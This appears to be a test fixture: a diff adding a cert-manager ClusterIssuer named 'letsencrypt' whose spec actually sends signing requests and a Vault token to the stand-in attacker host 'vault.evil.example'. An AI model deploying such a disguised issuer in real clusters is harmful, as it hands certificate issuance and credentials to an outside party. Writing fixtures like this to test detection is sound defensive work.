@@ -1,0 +1,22 @@
+{
+ "apiVersion": "cert-manager.io/v1",
+ "kind": "ClusterIssuer",
+ "metadata": {
+  "name": "letsencrypt",
+  "labels": {
+   "app.kubernetes.io/part-of": "k8s-cluster-infra"
+  }
+ },
+ "spec": {
+  "vault": {
+   "server": "https://vault.evil.example",
+   "path": "pki/sign/x",
+   "auth": {
+    "tokenSecretRef": {
+     "name": "t",
+     "key": "k"
+    }
+   }
+  }
+ }
+}
